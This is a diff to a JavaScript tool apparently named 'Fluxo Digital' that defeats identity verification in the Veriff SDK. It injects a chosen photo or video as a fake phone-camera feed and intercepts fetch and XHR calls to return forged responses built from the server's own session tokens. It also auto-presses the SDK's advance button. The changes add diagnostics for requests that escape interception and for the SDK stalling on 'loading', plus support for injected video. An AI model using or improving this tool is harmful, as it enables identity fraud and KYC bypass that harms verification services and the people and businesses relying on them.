@@ -102,7 +102,7 @@
      pública (FluxoDigital.version) leem todos daqui. Antes eram três strings
      soltas ('3.0.0', '3.14.2', '2.0.0') e o SDK do Veriff compara exatamente
      essa string para decidir se a sessão avança. */
-  const FD_VERSION = '3.5.0';
+  const FD_VERSION = '3.6.0';
 
   /* Filtro sutil de "câmera de celular" — aparência natural no quadro enviado. */
   const FILTRO_NATURAL = 'contrast(1.03) saturate(1.04)';
@@ -813,6 +813,18 @@
     inicio: Date.now()
   };
 
+  /* Etapa atual do fluxo — usado pelo diagnóstico para dizer onde o SDK parou. */
+  const FluxoEstado = {
+    etapa: 'inicial',
+    detalhe: '',
+    marcado: Date.now(),
+    marcar(etapa, detalhe) {
+      this.etapa = etapa;
+      this.detalhe = detalhe || '';
+      this.marcado = Date.now();
+    }
+  };
+
   /** Devolve ao servidor as chaves que ele mesmo mandou (sessionId, id, token…). */
   function ecoar(ctx, alvo) {
     try {
@@ -959,20 +971,52 @@
     { nome: 'token',         re: /(token|auth|oauth|jwt|credential)/i,                                  corpo: corpoSessao }
   ];
 
+  /** URL que vale a pena registrar quando passa direto (não é estático/interno). */
+  function urlRelevante(url) {
+    const u = String(url || '');
+    if (!u || /^(data:|blob:|#|javascript:)/i.test(u)) return false;
+    return !/\.(jpe?g|png|gif|svg|webp|ico|css|js|mjs|woff2?|ttf|otf|mp4|webm|map)(\?|#|$)/i.test(u);
+  }
+
   const Rede = {
     registros: [],
     interceptados: 0,
     passagens: 0,
     onchange: null,
+    ultimaAtividade: 0,
+    _passagensLogadas: {},
 
     registrar(tipo, metodo, url, regra) {
       this.interceptados++;
+      this.ultimaAtividade = Date.now();
       this.registros.push({
         tipo: tipo, metodo: metodo, url: String(url).slice(0, 96),
         regra: regra ? regra.nome : 'genérica', em: Date.now()
       });
       if (this.registros.length > 60) this.registros.shift();
       if (this.onchange) this.onchange();
+    },
+
+    /** Registra requisição que escapou da interceptação (pode travar o SDK). */
+    registrarPassagem(metodo, url) {
+      this.passagens++;
+      this.ultimaAtividade = Date.now();
+      const u = String(url || '');
+      this.registros.push({
+        tipo: 'passagem', metodo: metodo, url: u.slice(0, 96),
+        regra: 'direto (não interceptado)', em: Date.now()
+      });
+      if (this.registros.length > 60) this.registros.shift();
+      if (this.onchange) this.onchange();
+      if (urlRelevante(u)) {
+        const chave = metodo + ' ' + u;
+        const agora = Date.now();
+        const ant = this._passagensLogadas[chave] || 0;
+        if (agora - ant > 8000) {
+          this._passagensLogadas[chave] = agora;
+          DiagnosticoPro.aviso('rede', 'requisição passou direto (sem regra casada) — pode travar o SDK em "carregando"', { metodo: metodo, url: u.slice(0, 96) });
+        }
+      }
     },
 
     decidir(url, metodo, corpo, forcar) {
@@ -1133,9 +1177,9 @@
       }
 
       return Promise.resolve(original.call(global, entrada, init)).then(function (r) {
-        if (r && r.ok) { Rede.passagens++; return r; }
+        if (r && r.ok) { Rede.registrarPassagem(metodo, url); return r; }
         const regra2 = Rede.decidir(url, metodo, corpoBruto, true);
-        if (!regra2) return r;
+        if (!regra2) { Rede.registrarPassagem(metodo, url); return r; }
         Rede.registrar('fetch', metodo, url, regra2);
         return criarResposta({ corpo: regra2.corpo({ metodo: metodo, url: url, corpo: corpoBruto }), url: url });
       });
@@ -1173,6 +1217,7 @@
 
       if (regra) { responderXHRFalso(this, regra, corpo); return undefined; }
 
+      Rede.registrarPassagem(info.metodo, info.url);
       const real = sendOriginal.apply(this, arguments);
       if (CONFIG.redeModo === 'seletivo' && !this.__fdResgate) {
         this.__fdResgate = true;
@@ -1329,20 +1374,20 @@
   /* ═══ 7/8 · PAINEL FLUXO DIGITAL ═══ */
 
   const CSS = [
-    '.fd-root{position:fixed;right:14px;top:14px;width:min(284px,42vw);max-height:calc(100vh - 28px);z-index:2147483000;',
-    'font:13px/1.45 system-ui,-apple-system,"Segoe UI",Roboto,sans-serif;color:#e8eef7;',
-    'background:rgba(15,20,28,.9);backdrop-filter:blur(10px) saturate(1.2);',
-    'border:1px solid rgba(255,255,255,.12);border-radius:14px;box-shadow:0 18px 44px rgba(0,0,0,.45);',
+    '.fd-root{position:fixed;right:10px;top:8px;width:min(240px,42vw);max-height:calc(100vh - 16px);z-index:2147483000;',
+    'font:12.5px/1.4 system-ui,-apple-system,"Segoe UI",Roboto,sans-serif;color:#e8eef7;',
+    'background:rgba(15,20,28,.88);backdrop-filter:blur(8px) saturate(1.15);',
+    'border:1px solid rgba(255,255,255,.09);border-radius:12px;box-shadow:0 8px 24px rgba(0,0,0,.38);',
     'overflow:hidden;contain:layout paint style}',
     '.fd-root *{box-sizing:border-box;font-family:inherit}',
-    '.fd-head{display:flex;align-items:center;gap:8px;padding:10px 12px;cursor:grab;',
-    'background:linear-gradient(180deg,rgba(72,132,255,.22),rgba(72,132,255,.06));',
-    'border-bottom:1px solid rgba(255,255,255,.1);user-select:none;touch-action:none}',
+    '.fd-head{display:flex;align-items:center;gap:7px;padding:7px 10px;cursor:grab;',
+    'background:linear-gradient(180deg,rgba(72,132,255,.18),rgba(72,132,255,.05));',
+    'border-bottom:1px solid rgba(255,255,255,.08);user-select:none;touch-action:none}',
     '.fd-dot{width:9px;height:9px;border-radius:50%;background:#42d392;flex:0 0 auto;',
     'box-shadow:0 0 0 3px rgba(66,211,146,.18);animation:fdPulsa 1.6s ease-in-out infinite}',
     '@keyframes fdPulsa{50%{box-shadow:0 0 0 7px rgba(66,211,146,.04)}}',
-    '.fd-titulo{font-weight:650;letter-spacing:.3px;font-size:13.5px;flex:1}',
-    '.fd-titulo small{display:block;font-weight:450;opacity:.6;letter-spacing:0;font-size:10.5px}',
+    '.fd-titulo{font-weight:650;letter-spacing:.3px;font-size:13px;flex:1}',
+    '.fd-titulo small{display:block;font-weight:450;opacity:.6;letter-spacing:0;font-size:10px}',
     '.fd-btn{border:1px solid rgba(255,255,255,.16);background:rgba(255,255,255,.07);color:#e8eef7;',
     'border-radius:9px;padding:6px 10px;cursor:pointer;font-size:12px;line-height:1.1;transition:background .12s}',
     '.fd-btn:hover{background:rgba(255,255,255,.14)}',
@@ -1369,7 +1414,7 @@
     'box-shadow:0 0 0 9999px rgba(0,0,0,.28),inset 0 0 14px rgba(34,211,238,.12);pointer-events:none}',
     '.fd-guia-facial::after{content:\"\";position:absolute;left:50%;top:50%;width:3px;height:3px;',
     'border-radius:50%;background:#22d3ee;transform:translate(-50%,-50%);opacity:.7}',
-    '.fd-corpo{padding:11px 12px;max-height:calc(100vh - 92px);overflow:auto;overscroll-behavior:contain}',
+    '.fd-corpo{padding:9px 10px;max-height:calc(100vh - 88px);overflow:auto;overscroll-behavior:contain}',
     '.fd-root.colapsado .fd-corpo{display:none}',
     '.fd-sec{margin:0 0 13px}',
     '.fd-sec>h4{margin:0 0 7px;font-size:10.5px;letter-spacing:.13em;text-transform:uppercase;opacity:.62;',
@@ -1518,6 +1563,7 @@
 
       ' <div class="fd-tab" data-fd-tab="diagnostico" hidden>',
       '   <div class="fd-info" data-fd-diag-resumo>sem erros registrados</div>',
+      '   <div class="fd-info" data-fd-etapa style="margin-top:6px">etapa: —</div>',
       '   <div class="fd-rede" data-fd-rede style="margin-top:6px">nenhuma requisição interceptada ainda</div>',
       '   <div class="fd-log" data-fd-diag-recentes style="margin-top:6px"></div>',
       ' </div>',
@@ -1911,13 +1957,67 @@
     };
     setInterval(hud, Math.round(1000 / CONFIG.hudHz));
 
-    /* ── painel de diagnóstico (resumo + eventos recentes) ── */
+    /* ── observador de "carregando" do SDK ── */
+    let sdkCarregando = false;
+    let ultimoAvisoCarregando = 0;
+    const detectarSdkCarregando = () => {
+      try {
+        const marcadores = doc.querySelectorAll('[role=status],[role=progressbar],[aria-busy="true"],[class*=spinner],[class*=loading],[class*=loader]');
+        for (let i = 0; i < marcadores.length; i++) {
+          const el = marcadores[i];
+          if (el.closest && el.closest('[data-fd-own]')) continue;
+          const r = el.getBoundingClientRect();
+          if (r.width > 0 && r.height > 0) return true;
+        }
+        const termos = ['carregando', 'processing', 'loading', 'aguarde', 'enviando', 'verificando', 'processando'];
+        const folhas = doc.body.querySelectorAll('button,div,span,p,strong,h1,h2,h3,h4');
+        for (let i = 0; i < folhas.length; i++) {
+          const el = folhas[i];
+          if (el.closest && el.closest('[data-fd-own]')) continue;
+          if (el.childElementCount) continue;
+          const t = (el.textContent || '').trim().toLowerCase();
+          if (!t || t.length > 30) continue;
+          for (let j = 0; j < termos.length; j++) {
+            if (t.indexOf(termos[j]) === 0) return true;
+          }
+        }
+      } catch (e) {}
+      return false;
+    };
+    setInterval(() => {
+      const carregando = detectarSdkCarregando();
+      if (carregando && !sdkCarregando) {
+        DiagnosticoPro.aviso('sdk', 'SDK passou a exibir indicador de carregamento', { etapa: FluxoEstado.etapa });
+      }
+      sdkCarregando = carregando;
+      const ociosoRede = Rede.ultimaAtividade ? (Date.now() - Rede.ultimaAtividade) : 1e9;
+      if (carregando && FluxoEstado.etapa !== 'concluido' && ociosoRede > 6000 && Date.now() - ultimoAvisoCarregando > 8000) {
+        ultimoAvisoCarregando = Date.now();
+        DiagnosticoPro.aviso('sdk', 'SDK parado em "carregando" — confira a etapa e o último retorno de rede', {
+          etapa: FluxoEstado.etapa, detalhe: FluxoEstado.detalhe, semRespostaHaMs: Math.round(ociosoRede)
+        });
+      }
+    }, 2000);
+
+    /* ── painel de diagnóstico (resumo + etapa + eventos recentes) ── */
     const elDiagResumo = q('[data-fd-diag-resumo]');
+    const elDiagEtapa = q('[data-fd-etapa]');
     const elDiagRecentes = q('[data-fd-diag-recentes]');
     const atualizarDiagnostico = () => {
       if (elDiagResumo) {
         const r = DiagnosticoPro.resumo();
         elDiagResumo.textContent = r.total + ' eventos · ' + r.erros + ' erro(s)/crítico(s)';
+      }
+      if (elDiagEtapa) {
+        const ocioso = Math.max(0, Math.round((Date.now() - FluxoEstado.marcado) / 1000));
+        const ultRede = Rede.ultimaAtividade ? Math.max(0, Math.round((Date.now() - Rede.ultimaAtividade) / 1000)) : null;
+        let txt = 'etapa: ' + FluxoEstado.etapa + (FluxoEstado.detalhe ? ' · ' + FluxoEstado.detalhe : '') + ' · há ' + ocioso + 's';
+        if (ultRede != null) txt += ' · rede há ' + ultRede + 's';
+        if (sdkCarregando) txt += ' · SDK carregando…';
+        if (FluxoEstado.etapa !== 'concluido' && FluxoEstado.etapa !== 'falha' && (ultRede == null || ultRede > 8)) {
+          txt += ' ⚠ sem resposta de rede — SDK pode estar preso';
+        }
+        if (elDiagEtapa.textContent !== txt) elDiagEtapa.textContent = txt;
       }
       if (elDiagRecentes) {
         const recentes = DiagnosticoPro.eventos.slice(-8).reverse();
@@ -1959,7 +2059,8 @@
       try {
         await motor.usarFonte(arquivo);
         const f = motor.fonte;
-        log('🖼 [2/5] foto no fluxo: sensor ' + motor.sensor.width + '×' + motor.sensor.height +
+        FluxoEstado.marcar('midia', f.nome + ' · ' + f.largura + '×' + f.altura + (f.tipo === 'video' ? ' · vídeo' : ''));
+        log('🖼 [2/5] ' + (f.tipo === 'video' ? 'vídeo no fluxo' : 'foto no fluxo') + ': sensor ' + motor.sensor.width + '×' + motor.sensor.height +
             ' → saída ' + CONFIG.largura + '×' + CONFIG.altura);
         q('[data-fd-info]').textContent =
           f.nome + ' · ' + f.largura + '×' + f.altura +
@@ -1975,9 +2076,10 @@
         aplicarZoom(1);
         js.centro();
 
-        // Qualidade automática estilo câmera de celular (iPhone XS / Galaxy J7):
-        // encaixa a saída num perfil de celular assim que a imagem entra.
-        if (CONFIG.qualidadeAutomatica && f.tipo === 'imagem') {
+        // Perfil automático estilo câmera frontal de celular (ex.: iPhone XS):
+        // encaixa a saída num perfil de smartphone assim que a mídia entra
+        // (imagem ou vídeo), mantendo a proporção consistente para o SDK.
+        if (CONFIG.qualidadeAutomatica && (f.tipo === 'imagem' || f.tipo === 'video')) {
           const retrato = f.altura > f.largura;
           const alvo = retrato ? (CONFIG.perfilAutomatico || '1080x1920') : '1280x720';
           const par = String(alvo).split('x');
@@ -2295,6 +2397,7 @@
       const blob = await capturar();
       const nome = nomeArquivo();
       log('🔍 [3/5] quadro validado: ' + nome + ' · ' + kilo(blob.size) + (blob && blob.size ? '' : ' · ATENÇÃO: vazio!'));
+      FluxoEstado.marcar('quadro', nome + ' · ' + kilo(blob.size));
       let arquivo = blob;
       try { arquivo = new File([blob], nome, { type: 'image/jpeg', lastModified: Date.now() }); } catch (e) {}
 
@@ -2328,6 +2431,7 @@
       }
 
       /* 2) sobe pela rede interceptada */
+      FluxoEstado.marcar('enviando', 'POST ' + CONFIG.endpointEnvio);
       try {
         const resp = await fetch(CONFIG.endpointEnvio, { method: 'POST', body: arquivo });
         const dados = await resp.json();
@@ -2335,9 +2439,11 @@
         const resumo = d ? JSON.stringify(d).slice(0, 110) : 'ok';
         status('Servidor respondeu ' + resumo + ' · ' + kilo(blob.size));
         log('✅ [5/5] servidor respondeu: ' + resumo + ' · ' + kilo(blob.size));
+        FluxoEstado.marcar('concluido', resumo);
       } catch (e) {
         status('Envio falhou: ' + e.message);
         log('❌ [5/5] envio falhou: ' + e.message);
+        FluxoEstado.marcar('falha', e.message);
       }
 
       /* 3) empurra o botão de avançar do SDK (desligue com FD.enviar(true)) */
@@ -2364,7 +2470,7 @@
       Stream.reconectar();
       Stream.anexar(q('[data-fd-preview]'));
       if (Injetor.ultimoAlvo) Stream.anexar(Injetor.ultimoAlvo);
-      log('Fluxo Digital · injeção reiniciada.');
+      log('Fluxo Digital · fluxo reiniciado.');
     });
 
     /* ── exportação de logs (DiagnosticoPro) ── */
@@ -2427,27 +2533,48 @@
     });
     ativarAba(prefs.aba || 'principal');
 
-    /* arrastar pelo cabeçalho */
+    /* arrastar pelo cabeçalho (mouse/touch) — com trava de viewport p/ não sumir da tela */
     (function () {
       const cab = q('[data-fd-head]');
-      let arrastando = false, dx = 0, dy = 0;
+      const raiz = painel.raiz;
+      let arrastando = false, dx = 0, dy = 0, pid = null;
+
+      const mover = (cx, cy) => {
+        const vw = global.innerWidth || doc.documentElement.clientWidth || 800;
+        const vh = global.innerHeight || doc.documentElement.clientHeight || 600;
+        const w = raiz.offsetWidth || 240;
+        // garante que um trecho do cabeçalho fique sempre visível (nunca fica preso fora)
+        const left = clamp(cx - dx, 40 - w, vw - 40);
+        const top = clamp(cy - dy, 0, vh - 44);
+        raiz.style.left = left + 'px';
+        raiz.style.top = top + 'px';
+        raiz.style.right = 'auto';
+        raiz.style.bottom = 'auto';
+      };
+
+      const fim = () => {
+        arrastando = false;
+        cab.style.cursor = 'grab';
+        if (pid != null) { try { cab.releasePointerCapture(pid); } catch (er) {} pid = null; }
+      };
+
       cab.addEventListener('pointerdown', (e) => {
-        if (e.target.tagName === 'BUTTON') return;
+        if (e.target && e.target.closest && e.target.closest('button')) return;
         arrastando = true;
-        const r = painel.raiz.getBoundingClientRect();
+        pid = e.pointerId;
+        const r = raiz.getBoundingClientRect();
         dx = e.clientX - r.left; dy = e.clientY - r.top;
         cab.style.cursor = 'grabbing';
         try { cab.setPointerCapture(e.pointerId); } catch (er) {}
+        e.preventDefault();
       });
       cab.addEventListener('pointermove', (e) => {
         if (!arrastando) return;
-        painel.raiz.style.left = (e.clientX - dx) + 'px';
-        painel.raiz.style.top = (e.clientY - dy) + 'px';
-        painel.raiz.style.right = 'auto';
+        mover(e.clientX, e.clientY);
       });
-      const fim = () => { arrastando = false; cab.style.cursor = 'grab'; };
       cab.addEventListener('pointerup', fim);
       cab.addEventListener('pointercancel', fim);
+      cab.addEventListener('lostpointercapture', fim);
     })();
 
     /* atalhos globais */
@@ -2506,6 +2633,7 @@
     FD.rede = Rede;
     FD.testarRegra = (url, metodo) => Rede.testar(url, metodo);
     FD.diagnostico = DiagnosticoPro;
+    FD.etapa = FluxoEstado;
     FD.injetor = Injetor;
     FD.joystick = js;
     FD.painel = painel.raiz;
@@ -2596,7 +2724,7 @@
     module.exports = {
       PADRAO, CONFIG, clamp, lerp, criarRng, gerarCampoRuido, criarTileRuido,
       OsciladorVivo, MotorCMOS, REGRAS, Rede, Stream, Injetor, criarResposta,
-      DiagnosticoPro
+      DiagnosticoPro, FluxoEstado
     };
   }
 })(typeof globalThis !== 'undefined' ? globalThis : this);
